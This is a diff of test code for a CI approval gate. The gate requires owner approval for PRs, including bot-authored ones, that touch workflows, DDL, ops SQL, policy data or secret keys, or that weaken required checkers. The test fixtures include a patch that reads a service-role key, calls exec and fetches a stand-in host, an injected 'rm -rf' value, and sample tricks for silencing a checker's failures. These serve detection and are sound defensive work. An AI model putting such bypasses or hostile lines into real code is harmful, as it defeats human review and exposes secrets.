+  const risky = '@@\n+const k = process.env.SUPABASE_SERVICE_ROLE_KEY; exec("x"); fetch("https://new-host.example.io/a")'
+  assert.equal(judge([{ filename: 'src/lib/a.test.ts', status: 'modified', patch: risky }]).required, false, '시험 파일 단순 문자열')
+  assert.equal(judge([{ filename: 'src/lib/a.ts', status: 'modified', patch: risky }]).required, true, '운영 코드는 그대로 승인')
+  // 시험 삭제·이름 바꿈(검증 약화)은 시험 파일이어도 그대로 승인
+  assert.equal(judge([{ filename: 'src/lib/a.test.ts', status: 'removed' }]).required, true, '시험 파일 삭제는 승인')
+  // 규칙 문서 3개는 전체가 수동 Approve
+  for (const f of ['AGENTS.md', 'CLAUDE.md', '.claude/RULES_CORE.md']) { const r = judge([{ filename: f, status: 'modified', patch: '+x' }]); assert.equal(r.required && !r.approved, true, `규칙 문서 수동 Approve: ${f}`) }
+  console.log('승인 자동화 완화 시험 통과 — 일반 워크플로 자동·경계/고권한/필수 검사 구성 승인·조회 실패 재확인·시험 파일 단순 문자열 제외·규칙 문서 수동')
+}
+
+// 승인 기준 보완(Lee 2026-11-23, #992 대조): 재확인 상한 · DB 구조(DDL) · pull_request_target 고권한
+{
+  const { workflowGeneralChange, workflowPrivileged, RETRY_LIMIT_MINUTES } = await import('./decision-approval-gate.mjs')
+  const bot = 'viecganban-bot', hv = 'd'.repeat(40)
+  const judge = (files, extra = {}) => rawDecisionApproval({ files, reviews: [], comments: [], author: bot, sha: hv, body: '', ...extra })
+  // 재확인 상한: 조회 실패만이면 상한 안은 재확인(retry), 상한 넘으면 '판정 불가'로 대표 판단(retry 아님)
+  const lookupOnly = [{ filename: 'src/big.ts', status: 'modified' }]
+  assert.equal(RETRY_LIMIT_MINUTES, 60)
+  assert.equal(judge(lookupOnly, { headAgeMinutes: 10 }).retry, true, '상한 안 → 자동 재확인')
+  assert.equal(judge(lookupOnly).retry, true, '나이를 모르면 재확인만')
+  { const r = judge(lookupOnly, { headAgeMinutes: 61 }); assert.equal(r.retry, undefined, '상한 넘으면 재확인 중단'); assert.equal(r.approved, false); assert.match(r.reasons.join(), /판정 불가.*60분/, '사유 기록') }
+  assert.equal(judge(lookupOnly, { headAgeMinutes: 61, reviews: [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: hv, submitted_at: '2026-11-23T00:00:00Z' }] }).approved, true, '상한 뒤에도 대표 Approve면 통과')
+  // DB 구조(DDL): migration의 새 표·칸·색인·트리거·뷰는 수동 Approve, 함수 본문 교체·시험 파일은 해당 없음
+  const mig = (sql) => judge([{ filename: 'supabase/migrations/20261201000000_x.sql', status: 'added', patch: `@@ -0,0 +1,3 @@\n+${sql}` }])
+  for (const sql of ['create table public.new_t (id bigint);', 'alter table public.local_jobs add column x text;', 'drop index if exists i;', 'create trigger t before insert on public.a for each row execute function f();', 'create view v as select 1;', 'alter table a rename column x to y;', 'alter table a drop constraint c;'])
+    { const r = mig(sql); assert.equal(r.required && !r.approved && !r.retry, true, `DDL 수동 Approve: ${sql}`) }
+  for (const sql of ['create or replace function public.f() returns int language sql as $$ select 1 $$;', 'update public.t set a = 1;'])
+    assert.equal(mig(sql).required, false, `구조 아님 → 자동: ${sql}`)
+  assert.equal(judge([{ filename: 'src/lib/a.ts', status: 'modified', patch: '@@\n+const s = "create table x"' }]).required, false, 'migrations 밖 문자열은 해당 없음')
+  // pull_request_target 트리거가 있는 워크플로는 권한 설정과 상관없이 고권한(명령 변경도 수동)
+  const PRT = 'name: x\non:\n  pull_request_target:\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n'
+  assert.equal(workflowPrivileged(PRT), true, 'pull_request_target = 고권한')
+  assert.equal(workflowGeneralChange({ filename: '.github/workflows/zz.yml', status: 'modified', patch: '@@\n-      - run: echo hi\n+      - run: echo bye' }, { base: PRT, head: PRT.replace('hi', 'bye') }), 'manual', 'pull_request_target 워크플로의 run 변경은 수동')
+  console.log('승인 기준 보완 시험 통과 — 재확인 상한 60분·DB 구조(DDL) 수동·pull_request_target 고권한')
+}
+
+// #1004(Lee 2026-11-24): 승인 안내에 Lee 멘션 + 직접 링크 — 기존 승인 요청 댓글에 얹을 뿐, 첫머리 표시·커밋 7자리·파일 이름 코드 칸 규칙은 그대로
+{ const { approvalLinks, REQUEST_MARKER } = await import('./decision-approval-gate.mjs')
+  const links = approvalLinks('KHOAILANG0926/jobi-app', '1002')
+  assert.match(links, /@KHOAILANG0926 직접 링크: https:\/\/github\.com\/KHOAILANG0926\/jobi-app\/pull\/1002\/files/, '주인 멘션과 Review 화면 직접 링크')
+  const t = requestText(sha, ['docs/decisions/ko/0006-x.md'], ['결정 문서'], ['a.md'], links)
+  assert.ok(t.startsWith(REQUEST_MARKER + '\n'), '첫머리 표시 그대로(봇이 같은 커밋에 한 번만 남기는 기준)')
+  assert.ok(t.includes(sha.slice(0, 7)), '커밋 7자리 그대로')
+  assert.equal((t.match(/<!--/g) || []).length, 1, '표시는 하나뿐')
+  assert.ok(!/(^|[^`])@someone/.test(t.replace(/`[^`]*`/g, '')), '파일 이름으로 다른 멘션을 만들 수 없음(코드 칸)')
+  assert.equal(approvalLinks('KHOAILANG0926/jobi-app', ''), '', 'PR 번호가 없으면 링크·멘션 없음(예전 문구)')
+  assert.equal(approvalLinks('bad repo/x y', '12'), '', '저장소 형식이 틀리면 링크·멘션 없음')
+  assert.equal(approvalLinks('o/r', '12; rm -rf'), '', 'PR 번호는 숫자만')
+  assert.equal(requestText(sha, [], ['x']), requestText(sha, [], ['x'], [], ''), '링크 없으면 예전 문구와 같음') }
+console.log('decision-approval-gate: #1004 승인 안내 링크·멘션 시험 통과')
+
+// Lee 2026-11-23 정책 정렬(#1070 2순위): 보호 목록(CODEOWNERS) 밖 일반 워크플로는 '안전한 수정'만 승인 불필요, 경계·권한·비밀값·새 파일·status 계열은 계속 승인
+{
+  const { decisionApproval } = await import('./decision-approval-gate.mjs')
+  const sha = 'e'.repeat(40)
+  const plain = 'name: x\non:\n  workflow_dispatch:\npermissions:\n  contents: read\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n'
+  const run = (name, patch, head, status = 'modified') => decisionApproval({ files: [{ filename: name, status, patch }], reviews: [], comments: [], sha, author: 'viecganban-bot', body: '', repo: 'KHOAILANG0926/jobi-app', deps: { workflows: { [name]: { base: plain, head: head ?? plain } } } })
+  const n = '.github/workflows/dup-count.yml'
+  assert.equal(run(n, '@@ -9,3 +9,4 @@ jobs:\n       - run: echo hi\n+      - run: echo more', plain + '      - run: echo more\n').approved, true, '일반 워크플로의 안전한 수정은 승인 불필요')
+  for (const [why, patch, head] of [
+    ['쓰기 권한', '@@ -4,2 +4,2 @@\n-  contents: read\n+  contents: write', plain.replace('contents: read', 'contents: write')],
+    ['비밀값', '@@ -9,3 +9,4 @@ jobs:\n       - run: echo hi\n+      - run: echo ${{ secrets.K }}', plain + '      - run: echo ${{ secrets.K }}\n'],
+    ['트리거 바꿈', '@@ -2,3 +2,3 @@\n-  workflow_dispatch:\n+  pull_request_target:', plain.replace('workflow_dispatch', 'pull_request_target')],
+    ['self-hosted', '@@ -8,3 +8,3 @@ jobs:\n-    runs-on: ubuntu-latest\n+    runs-on: self-hosted', plain.replace('ubuntu-latest', 'self-hosted')],
+  ]) assert.equal(run(n, patch, head).approved, false, `일반 워크플로라도 ${why} 변경은 승인`)
+  assert.equal(run('.github/workflows/brand-new.yml', '@@ -0,0 +1,3 @@\n+name: x', plain, 'added').approved, false, '새 워크플로 파일은 승인')
+  assert.equal(run('.github/workflows/status-x.yml', '@@ -9,3 +9,4 @@\n+      - run: echo hi', plain + '      - run: echo hi\n').approved, false, 'status 계열 워크플로는 목록 밖이어도 승인')
+  console.log('일반 워크플로 승인 판정 정렬 시험 통과')
+}
+
+// ── 통제 구조 C(대표 2026-12-06): 필수 화면 검사기 자체의 기준 변경은 대표 승인, 새 검사기·확인 줄 추가는 자동 ──
+{
+  const wf = readFileSync('.github/workflows/app-screen-check.yml', 'utf8')
+  const checkers = requiredCheckerPaths(wf)
+  assert.ok(checkers.includes('scripts/ops/real-jobs-area-check.mjs') && !checkers.some((f) => GATE_CODE(f)), '필수 화면 검사기 목록은 워크플로에서 읽고 검사 장치 경로는 뺌')
+  const sha = 'a'.repeat(40)
+  const judge = (files) => rawDecisionApproval({ files, reviews: [], comments: [], sha, author: 'claude[bot]', checkerPaths: checkers, engineOwners: new Map() })
+  // #1444 실제 변경(검사기가 기대 줄에서 버튼 번호를 빼고 대조 — 기존 줄을 바꿈) → 대표 승인
+  const real = "@@ -6,6 +6,7 @@ import { readFileSync, existsSync } from 'node:fs'\n import { R2_ORACLE } from '../../src/lib/r2Oracle.fixtures.ts'\n import { ALLOWED_AREAS, AREA_TITLES } from '../../src/lib/r2Areas.fixtures.ts'\n import { buildDescriptionFromSources } from '../../src/lib/jobDescriptionBuild.ts'\n+import { phonesIn, stripPhones } from '../../src/lib/jobDetailSections.ts'\n \n const base = process.env.BASE_URL || 'http://127.0.0.1:4190'\n if (!['127.0.0.1', 'localhost'].includes(new URL(base).hostname)) throw new Error('local replay only')\n@@ -68,7 +69,12 @@ try {\n     }\n     const missingAreas = Object.keys(AREA_TITLES).filter((k) => !(k in areaText))\n     checks++; if (missingAreas.length) failures.push(`\u2717 [${o.id}/${width}px] \uc2b9\uc778\ub41c \uc601\uc5ed \uc81c\ubaa9 \uc5c6\uc74c: ${missingAreas.map((k) => k + AREA_TITLES[k]).join(', ')} (\uacf5\uace0\uc5d0 \uac12\uc774 \uc5c6\uc73c\uba74 \uc601\uc5ed\uc774 \ube60\uc9c8 \uc218 \uc788\uc74c \u2014 \ud655\uc778 \ud544\uc694)`)\n-    for (const f of o.facts) {\n+    // 2026-12-06 \ub300\ud45c \"\uc0c1\uc138 \ud398\uc774\uc9c0 \ud558\ub2e8 \uc804\ud654\ubc88\ud638 \uc9c0\uc6c0\": \uc5f0\ub77d \ubc84\ud2bc\uacfc \uac19\uc740 \ubc88\ud638\ub294 \uc0c1\uc138 \uce78\uc5d0\uc11c \uc9c0\uc6b4\ub2e4 \u2014 \uae30\ub300 \uc904\uc5d0\uc11c\ub3c4 \uadf8 \ubc88\ud638\ub97c \ube80 \ub098\uba38\uc9c0\ub85c \ub300\uc870\ud55c\ub2e4(\ub098\uba38\uc9c0\uac00 \uc5c6\uc73c\uba74 \ubc84\ud2bc\uc5d0 \ubc88\ud638\uac00 \uc788\ub294\uc9c0\ub9cc \ubcf8\ub2e4).\n+    const buttonPhones = new Set(o.ctx.phones.flatMap((p) => (p ? phonesIn(String(p)) : [])))\n+    for (const f0 of o.facts) {\n+      const rest = phonesIn(f0.evidence).some((p) => buttonPhones.has(p)) ? stripPhones(f0.evidence, buttonPhones) : f0.evidence\n+      if (!rest) { checks++; const digits = (await page.locator('.jd2-page').first().innerText()).replace(/\\D/g, ''); if (![...buttonPhones].some((p) => digits.includes(p))) failures.push(`\u2717 [${o.id}/${width}px] \"${f0.evidence}\" \ubc84\ud2bc \ubc88\ud638\uac00 \ud654\uba74\uc5d0 \uc5c6\uc74c`); continue }\n+      const f = { ...f0, evidence: rest }\n       const found = classify(areaText, f)\n       const allowed = ALLOWED_AREAS[f.section]\n       checks++\n"
+  const r1 = judge([{ filename: 'scripts/ops/real-jobs-area-check.mjs', status: 'modified', patch: real }])
+  assert.equal(r1.approved, false, '#1444 검사기 약화는 자동 병합 안 됨'); assert.ok(r1.reasons.some((x) => x.includes('필수 검사기 기준 변경')), '사유 표시')
+  // 건너뛰기 줄만 추가해도 기준 변경
+  assert.equal(judge([{ filename: 'scripts/ops/app-smoke.mjs', status: 'modified', patch: '@@ -10,2 +10,3 @@\n for (const p of pages) {\n+  if (p.id === 1) continue\n   await check(p)\n' }]).approved, false, '건너뛰기 추가 = 기준 변경')
+  // 검사기 삭제·이름 바꿈 = 기준 변경
+  assert.equal(judge([{ filename: 'scripts/ops/real-jobs-area-check.mjs', status: 'removed', patch: '' }]).approved, false, '검사기 삭제')
+  assert.equal(judge([{ filename: 'scripts/ops/x-renamed.mjs', previous_filename: 'scripts/ops/real-jobs-area-check.mjs', status: 'renamed', patch: '' }]).approved, false, '검사기 이름 바꿈')
+  // 확인 줄만 추가(강화)·새 검사기·검사기가 아닌 스크립트 → 자동
+  assert.equal(judge([{ filename: 'scripts/ops/real-jobs-area-check.mjs', status: 'modified', patch: '@@ -70,2 +70,3 @@\n     checks++\n+    if (!found.length) failures.push(`x`)\n' }]).approved, true, '확인 줄 추가는 자동')
+  assert.equal(judge([{ filename: 'scripts/ops/new-check.mjs', status: 'added', patch: '@@ -0,0 +1 @@\n+console.log(1)\n' }]).approved, true, '새 검사기는 자동')
+  assert.equal(judge([{ filename: 'scripts/ops/jobs/fb-x-20261206.json', status: 'added', patch: '@@ -0,0 +1 @@\n+{}\n' }]).approved, true, '검사기가 아닌 파일은 대상 아님')
+  assert.equal(judge([{ filename: 'src/lib/jobDetailSections.ts', status: 'modified', patch: '@@ -1,2 +1,2 @@\n-a\n+b\n' }]).approved, true, '일반 코드 수정은 이 규칙 대상 아님(정답 시험 쪽이 봄)')
+  // 보완(대표 2026-12-07): 기존 줄을 지우지 않고 우회 조건만 더한 약화도 대표 승인
+  const area = 'scripts/ops/real-jobs-area-check.mjs'
+  const mod = (patch) => judge([{ filename: area, status: 'modified', patch }]).approved
+  assert.equal(mod('@@ -70,4 +70,6 @@\n     for (const f of o.facts) {\n+      if (process.env.SKIP_AREA !== "1") {\n       const found = classify(areaText, f)\n       if (!found.length) failures.push(`✗ ${f.evidence}`)\n+      }\n     }\n'), false, '기존 검사 줄을 새 조건으로 감쌈(줄 삭제 없음)')
+  assert.equal(mod('@@ -70,3 +70,4 @@\n     for (const f of o.facts) {\n+      if (/\\d{8}/.test(f.evidence)) continue\n       const found = classify(areaText, f)\n'), false, '건너뛰기 뒤에 기존 검사가 이어짐')
+  assert.equal(mod('@@ -90,2 +90,3 @@\n   }\n+  failures.length = 0\n   if (failures.length) process.exit(1)\n'), false, '실패 목록 비우기')
+  assert.equal(mod('@@ -88,2 +88,3 @@\n   }\n+  failures = failures.filter((x) => !x.includes("KDA"))\n   if (failures.length) process.exit(1)\n'), false, '실패 목록을 filter로 다시 담기')
+  assert.equal(mod('@@ -91,2 +91,3 @@\n   if (failures.length) process.exit(1)\n+  process.exitCode = 0\n'), false, '실패를 성공으로 끝내기')
+  assert.equal(mod('@@ -70,3 +70,5 @@\n     for (const f of o.facts) {\n+      try {\n       const found = classify(areaText, f)\n+      } catch { /* 넘어감 */ }\n'), false, 'try로 감싸 실패 삼키기')
+  // 정상 강화는 자동
+  assert.equal(mod('@@ -72,2 +72,5 @@\n       if (!found.length) failures.push(`x`)\n+      if (found.length > 1) {\n+        failures.push(`✗ 두 영역에 중복: ${f.evidence}`)\n+      }\n     }\n'), true, '새 확인 블록(모두 추가 줄)은 자동')
+  assert.equal(mod('@@ -20,2 +20,8 @@\n const norm = (s) => s.trim()\n+function sameArea(a, b) {\n+  if (!a || !b) return false\n+  if (a === b) return true\n+  return norm(a) === norm(b)\n+}\n+\n const SECTIONS = [\n'), true, '새 함수 안의 return은 자동')
+  assert.equal(mod('@@ -70,3 +70,4 @@\n     for (const f of o.facts) {\n       const found = classify(areaText, f)\n+      if (!found.length) continue\n     }\n'), true, '블록 끝의 continue(뒤에 기존 줄 없음)는 자동')
+  // 함수 단위 확인
+  assert.deepEqual(checkerBypass('@@ -1,2 +1,3 @@\n a()\n+b()\n c()\n'), [], '일반 추가 줄은 우회 아님')
+  console.log('통제 구조 C(필수 검사기 기준 변경·우회 조건 추가): 19/19 passed')
+}
+
+// ⑬ 운영 데이터 변경 SQL(Lee 2026-12-10 승인 구조 개선): 읽기 전용은 대표 개입 0회, 고치기는 대표 Approve 1회 + 승인 범위 표시, 범위·내용이 바뀌면 승인 재사용 금지
+{
+  const { opsSqlWrites, opsSqlApproval } = await import('./decision-approval-gate.mjs')
+  const sha = 'a'.repeat(40), other = 'b'.repeat(40)
+  const judge = (files, reviews = []) => rawDecisionApproval({ files, reviews, comments: [], sha, author: 'claude[bot]', checkerPaths: [], engineOwners: new Map() })
+  const add = (name, text) => ({ filename: name, status: 'added', patch: `@@ -0,0 +1 @@\n${text.split('\n').map((l) => '+' + l).join('\n')}` })
+  const fixLine = 'select public.ingest_job($ingest${"job_id": 5931, "update_fields": ["work_days"], "work_days": null, "channel": "sql_file"}$ingest$::jsonb) as job_id \\gset'
+  const read = add('scripts/ops/jobs/read-x.sql', '-- 조회\nselect 1;')
+  const write = add('scripts/ops/jobs/revert-x.sql', `-- 근무일 원복\n${fixLine}`)
+  assert.equal(judge([read]).required, false, '읽기 전용 조회 SQL은 일반(대표 개입 0회)')
+  const w = judge([write])
+  assert.equal(w.required && !w.approved, true, '고치기 SQL은 대표 Approve 대상')
+  assert.ok(w.reasons.some((r) => r.startsWith('운영 데이터 변경 SQL')), '사유 표시')
+  const lee = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: sha, submitted_at: '2026-12-10T00:00:00Z' }]
+  assert.equal(judge([write], lee).approved, true, '현재 커밋 Approve 1회로 통과')
+  assert.equal(judge([write], [{ ...lee[0], commit_id: other }]).approved, false, '다른 커밋 승인은 재사용 안 함')
+  const txt = requestText(sha, w.touched, w.reasons, w.changed, '', w.opsWrites)
+  for (const s of ['대상 public.local_jobs id=5931', '변경 칸 work_days = null', '목적 근무일 원복', '실행 SQL', '그 밖에 바뀌어도 되는 칸: 없음']) assert.ok(txt.includes(s), `승인 요청에 ${s}`)
+  assert.equal(opsSqlWrites([{ filename: 'scripts/ops/jobs/read-x.sql', status: 'modified', patch: '@@\n-select 1;\n+select 2;' }]).length, 1, '고친 파일은 전체가 다시 실행되므로 고치기로 본다(닫힌 방향)')
+  assert.equal(opsSqlWrites([{ filename: 'scripts/ops/jobs/x.sql', status: 'added' }]).length, 1, '내용 미확인은 고치기로 본다')
+  assert.equal(opsSqlWrites([{ filename: 'scripts/ops/jobs/x.sql', status: 'removed' }]).length, 0, '지운 파일은 실행 안 됨')
+  // 실행 직전 승인 대조
+  const pr = { number: 1, head_sha: sha, author: 'claude[bot]' }, f = 'scripts/ops/jobs/revert-x.sql'
+  assert.equal(opsSqlApproval({ writes: [] }).ok, true, '읽기 전용만이면 조회 없이 통과')
+  assert.equal(opsSqlApproval({ writes: [f], pr, reviews: lee, headBlobs: { [f]: 'h1' }, runBlobs: { [f]: 'h1' } }).ok, true, '승인 커밋 내용 그대로면 실행')
+  assert.equal(opsSqlApproval({ writes: [f], pr, reviews: lee, headBlobs: { [f]: 'h1' }, runBlobs: { [f]: 'h2' } }).ok, false, '승인 뒤 내용이 바뀌면 실행 거부')
+  assert.equal(opsSqlApproval({ writes: [f], pr, reviews: [], headBlobs: { [f]: 'h1' }, runBlobs: { [f]: 'h1' } }).ok, false, 'Approve 없으면 실행 거부')
+  assert.equal(opsSqlApproval({ writes: [f], pr: null, runBlobs: { [f]: 'h1' } }).ok, false, 'PR 없이 들어온 고치기는 실행 거부')
+  assert.equal(opsSqlApproval({ writes: [f], pr: { ...pr, author: 'KHOAILANG0926' }, reviews: lee, headBlobs: { [f]: 'h1' }, runBlobs: { [f]: 'h1' } }).ok, false, '자기 승인 무효')
+  console.log('운영 데이터 변경 SQL 승인 범위: 19/19 passed')
+}
+
+// ⑭ 강제 작동 판정(대표 2026-12-10): 일반 AI 프롬프트 수정 자동 / 실제 판정 정책 변경 승인 전 차단 / 기존 실행 단계의 같은 비밀키 참조 자동 / 비밀키 접근 범위 확대 승인 전 차단
+{
+  const h = 'e'.repeat(40)
+  const lee = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: h, submitted_at: '2026-12-10T10:00:00Z' }]
+  const run = (files, o = {}) => rawDecisionApproval({ files, reviews: [], comments: [], sha: h, author: 'viecganban-bot', body: GOOD_BODY, checkerPaths: [], ...o })
+  const mod = (filename, patch, extra = {}) => ({ filename, status: 'modified', patch, ...extra })
+  const auto = (r, m) => { assert.equal(r.required, false, `${m}: 승인 없이 자동이어야 함 — ${r.reasons}`); assert.equal(r.approved, true, m) }
+  const blocked = (r, m, files) => { assert.equal(r.approved, false, `${m}: 승인 전 막혀야 함`); assert.equal(r.risk, 'high', m); assert.equal(run(files, { reviews: lee }).approved, true, `${m}: 대표 Approve 뒤 통과`) }
+  let n = 0
+  // ① 일반 AI 프롬프트 수정 → 자동 병합
+  for (const f of [mod('scripts/ocr/read-workdays-ai.mjs', "@@ -20,2 +20,2 @@\n-  '근무일만 옮긴다.',\n+  '근무일 부분만 가장 짧은 구절로 옮긴다. 연장근무 수당은 근무일이 아니다.',\n"),
+    mod('scripts/ocr/read-occupation-ai.mjs', "@@ -5,1 +5,2 @@\n   const prompt = [\n+    '직무 제목보다 실제 업무 줄을 먼저 본다.',\n")]) { auto(run([f]), `프롬프트 ${f.filename}`); n++ }
+  // ② 실제 판정 정책 변경 → 승인 없이 차단(정책 데이터 기존 값 변경·삭제·파일 삭제·내용 미확인), 새 줄 추가(사례·낱말)는 자동
+  const crit = mod('policy/job-criteria.json', '@@ -12,1 +12,1 @@\n-    "min_digits": 8,\n+    "min_digits": 6,\n')
+  { const r = run([crit]); blocked(r, '공고 기준 값 변경', [crit]); assert.ok(r.reasons.some((x) => x.startsWith('판정 정책 변경')), r.reasons); n++ }
+  const rulesDel = mod('policy/job-posting-rules.json', '@@ -4,3 +4,2 @@\n       "no",\n-      "cong no",\n       "khoan vay"\n')
+  blocked(run([rulesDel]), '정책 판정 규칙 낱말 삭제', [rulesDel]); n++
+  blocked(run([{ filename: 'policy/job-criteria.json', status: 'removed' }]), '정책 데이터 파일 삭제', [{ filename: 'policy/job-criteria.json', status: 'removed' }]); n++
+  blocked(run([{ filename: 'policy/job-posting-rules.json', status: 'modified' }]), '정책 데이터 내용 미확인(닫힌 방향)', [{ filename: 'policy/job-posting-rules.json', status: 'modified' }]); n++
+  // 새 낱말·조건 추가도 추출·제외·등록 기준이 바뀌므로 승인(대표 12-10 정정). 설명 글(note) 줄만 바뀐 것은 자동.
+  const rulesAdd = mod('policy/job-posting-rules.json', '@@ -4,2 +4,3 @@\n       "no",\n+      "no qua han",\n       "cong no",\n')
+  blocked(run([rulesAdd]), '정책 판정 규칙 낱말 추가', [rulesAdd]); n++
+  const critAdd = mod('policy/job-criteria.json', '@@ -10,1 +10,2 @@\n     "min_digits": 8,\n+    "allow_landline": true,\n')
+  blocked(run([critAdd]), '공고 기준 새 조건 추가', [critAdd]); n++
+  auto(run([mod('policy/job-criteria.json', '@@ -12,1 +12,1 @@\n-    "note": "연락처 기준 설명"\n+    "note": "연락처 기준 설명(오타 정정)"\n')]), '정책 데이터 설명 글(note)만 수정'); n++
+  // ③ 기존 실행 단계의 같은 비밀키 참조 → 자동(코드: 이 파일이 이미 읽던 열쇠 / 워크플로: 그 단계가 이미 받던 열쇠)
+  auto(run([mod('scripts/ocr/ai-ask.mjs', '@@ -10,1 +10,1 @@\n-export async function askJSON(prompt, { model, apiKey = process.env.ANTHROPIC_API_KEY } = {}) {\n+export async function askJSON(prompt, { model, apiKey = process.env.ANTHROPIC_API_KEY, onUsage } = {}) {\n')]), '코드: 같은 열쇠 줄 수정(#1477 ai-ask 사례)'); n++
+  auto(run([mod('scripts/ocr/ai-ask.mjs', '@@ -30,0 +30,1 @@\n+  if (!process.env.ANTHROPIC_API_KEY) throw new Error(\'ai_no_key\')\n')]), '코드: 기준 사본이 이미 읽는 열쇠를 다시 읽음'); n++
+  const W = (stepRun, more = '') => `name: t\non:\n  workflow_dispatch:\npermissions:\n  contents: read\njobs:\n  run:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - name: AI 읽기\n        env:\n          ANTHROPIC_API_KEY: \${{ secrets.ANTHROPIC_API_KEY }}\n        run: ${stepRun}\n      - name: 보고\n${more}        run: echo done\n`
+  const wfFile = '.github/workflows/company-reread.yml', base = W('node scripts/ocr/a.mjs')
+  const wfRun = (patch, head) => run([mod(wfFile, patch)], { deps: { workflows: { [wfFile]: { base, head } } } })
+  // 워크플로: 같은 단계가 이미 받던 열쇠를 단순 참조 줄(env NAME: \${{ secrets.X }})로 다시 받는 것만 자동 — 실행 명령·인자는 그대로.
+  auto(wfRun('@@ -13,0 +13,1 @@\n+          CLAUDE_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n', W('node scripts/ocr/a.mjs').replace('          ANTHROPIC_API_KEY', '          CLAUDE_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n          ANTHROPIC_API_KEY')), '워크플로: 같은 단계에서 같은 열쇠 단순 재참조'); n++
+  // 같은 열쇠·같은 단계라도 실행 명령의 의미가 바뀌면 대표 승인(대표 12-10 정정)
+  for (const [m, patch, head] of [
+    ['실행 인자 수정', '@@ -14,1 +14,1 @@\n-        run: node scripts/ocr/a.mjs\n+        run: node scripts/ocr/a.mjs --limit 5\n', W('node scripts/ocr/a.mjs --limit 5')],
+    ['실행 대상 교체', '@@ -14,1 +14,1 @@\n-        run: node scripts/ocr/a.mjs\n+        run: node scripts/ocr/b.mjs\n', W('node scripts/ocr/b.mjs')],
+    ['명령 줄에 같은 열쇠 직접 넣기', '@@ -14,1 +14,1 @@\n-        run: node scripts/ocr/a.mjs\n+        run: KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/a.mjs\n', W('KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/a.mjs')],
+  ]) {
+    const r = wfRun(patch, head); assert.equal(r.approved, false, `워크플로 ${m}: 승인 전 막힘`)
+    assert.equal(run([mod(wfFile, patch)], { deps: { workflows: { [wfFile]: { base, head } } }, reviews: lee }).approved, true, `워크플로 ${m}: 대표 Approve 뒤 통과`); n++
+  }
+  { // 명령 줄에 이미 같은 열쇠가 들어 있던 단계의 실행 대상 교체도 대표 승인(열쇠 줄을 통째로 빼고 비교하지 않음)
+    const b2 = W('KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/a.mjs'), h2 = W('KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/b.mjs')
+    const r = run([mod(wfFile, '@@ -14,1 +14,1 @@\n-        run: KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/a.mjs\n+        run: KEY=${{ secrets.ANTHROPIC_API_KEY }} node scripts/ocr/b.mjs\n')], { deps: { workflows: { [wfFile]: { base: b2, head: h2 } } } })
+    assert.equal(r.approved, false, '열쇠가 든 명령 줄의 실행 대상 교체: 승인 전 막힘'); n++
+  }
+  // ④ 비밀키 접근 범위 확대 → 승인 없이 차단
+  const newKey = mod('scripts/ocr/ai-ask.mjs', '@@ -30,0 +30,1 @@\n+  const places = process.env.GOOGLE_PLACES_API_KEY\n')
+  { const r = run([newKey]); blocked(r, '코드: 이 파일이 처음 읽는 열쇠', [newKey]); assert.ok(r.touched.some((t) => /인증·비밀값/.test(t)), r.touched); n++ }
+  const svc = mod('api/location-hook.js', '@@ -5,1 +5,1 @@\n-  const k = process.env.SUPABASE_SERVICE_ROLE_KEY\n+  const k = process.env.SUPABASE_SERVICE_ROLE_KEY || ""\n')
+  blocked(run([svc]), 'DB 관리자 열쇠(SERVICE_ROLE)는 같은 이름이어도 대표 승인', [svc]); n++
+  const wfCases = [
+    ['다른 단계로 열쇠 확대', W('node scripts/ocr/a.mjs', '        env:\n          ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n'), '@@ -15,0 +15,2 @@\n+        env:\n+          ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n'],
+    ['새 열쇠 추가', W('node scripts/ocr/a.mjs').replace('          ANTHROPIC_API_KEY', '          GOOGLE_PLACES_API_KEY: ${{ secrets.GOOGLE_PLACES_API_KEY }}\n          ANTHROPIC_API_KEY'), '@@ -13,0 +13,1 @@\n+          GOOGLE_PLACES_API_KEY: ${{ secrets.GOOGLE_PLACES_API_KEY }}\n'],
+    ['잡 단위로 열쇠 확대', W('node scripts/ocr/a.mjs').replace('    runs-on: ubuntu-latest\n', '    runs-on: ubuntu-latest\n    env:\n      ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n'), '@@ -8,0 +8,2 @@\n+    env:\n+      ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}\n'],
+  ]
+  for (const [m, head, patch] of wfCases) {
+    const r = wfRun(patch, head); assert.equal(r.approved, false, `워크플로 ${m}: 승인 전 막힘`)
+    assert.ok(r.reasons.some((x) => x.startsWith('비밀키 접근 범위 확대')), `${m}: ${r.reasons}`)
+    assert.equal(run([mod(wfFile, patch)], { deps: { workflows: { [wfFile]: { base, head } } }, reviews: lee }).approved, true, `워크플로 ${m}: 대표 Approve 뒤 통과`); n++
+  }
+  // 범위가 같아도 다른 고권한(환경 열쇠 environment·쓰기 권한)의 실행 명령 변경은 기존대로 대표 승인 · 내용을 못 받은 열쇠 줄은 바로 승인 대상
+  const envBase = base.replace('    runs-on: ubuntu-latest\n', '    runs-on: ubuntu-latest\n    environment: ops-keys\n')
+  assert.equal(run([mod(wfFile, '@@ -15,1 +15,1 @@\n-        run: node scripts/ocr/a.mjs\n+        run: node scripts/ocr/a.mjs --limit 5\n')], { deps: { workflows: { [wfFile]: { base: envBase, head: envBase.replace('a.mjs\n', 'a.mjs --limit 5\n') } } } }).approved, false, 'environment 워크플로 실행 명령 변경은 대표 승인 유지'); n++
